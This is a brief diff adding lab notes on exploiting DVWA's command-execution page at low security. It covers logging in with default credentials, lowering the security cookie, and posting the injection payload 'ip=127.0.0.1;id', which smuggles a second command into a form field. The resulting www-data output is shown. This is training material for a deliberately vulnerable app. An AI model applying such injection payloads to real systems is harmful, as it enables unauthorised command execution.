@@ -1,0 +1,10 @@
+# DVWA command execution (low security)
+Steps:
+1. Login `admin:password`.
+2. Set security level to low (update `security` cookie).
+3. POST payload `ip=127.0.0.1;id` to `/dvwa/vulnerabilities/exec/`.
+
+Output snippet:
+```
+uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
